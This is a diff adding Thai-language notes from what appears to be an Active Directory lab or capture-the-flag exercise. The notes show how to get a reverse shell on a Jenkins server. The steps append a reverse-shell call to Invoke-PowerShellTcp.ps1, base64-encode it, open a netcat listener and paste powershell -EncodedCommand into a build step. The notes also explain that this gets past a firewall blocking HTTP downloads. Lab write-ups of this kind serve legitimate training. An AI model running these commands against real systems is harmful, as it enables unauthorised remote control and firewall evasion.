@@ -67,6 +67,52 @@ http://172.16.3.11:8080/ <-- เยี่ยมชมหน้าเว็บแ
 ---
 ### Flag 8
 
+ทำ RevShell บน Jenkins ก่อน
+
+**ขั้นที่ 1 — Encode script เป็น base64 บน Student VM**
+```powershell
+$script = Get-Content C:\AD\Tools\Invoke-PowerShellTcp.ps1 -Raw
+$script += "`nPower -Reverse -IPAddress 172.16.100.68 -Port 443"
+$bytes = [System.Text.Encoding]::Unicode.GetBytes($script)
+$encoded = [Convert]::ToBase64String($bytes)
+$encoded | clip
 ```
 
+**ขั้นที่ 2 — เปิด nc Listener รอก่อน**
+```powershell
+C:\AD\Tools\netcat-win32-1.12\nc64.exe -lvp 443
 ```
+
+**ขั้นที่ 3 — ใส่ใน Jenkins Build Step**
+```
+powershell.exe -EncodedCommand <base64ที่ copy ไว้>
+```
+
+**ขั้นที่ 4 — กด Build Now**
+```
+รอ shell กลับมาที่ nc ครับ
+```
+
+
+## ทำไม EncodedCommand ถึงได้ผล
+
+```
+HFS ❌ — Firewall บล็อก
+iwr  ❌ — Firewall บล็อก
+EncodedCommand ✅ — ไม่ต้องโหลดไฟล์จากภายนอก
+                    ยัด script เข้าไปตรงๆ เลย
+```
+
+---
+
+## จดไว้ครับ — Pattern นี้ใช้บ่อยมาก
+
+```
+Network บล็อก HTTP
+        ↓
+ใช้ EncodedCommand แทน
+        ↓
+ไม่ต้องพึ่ง HTTP Server เลย
+```
+
+🎯
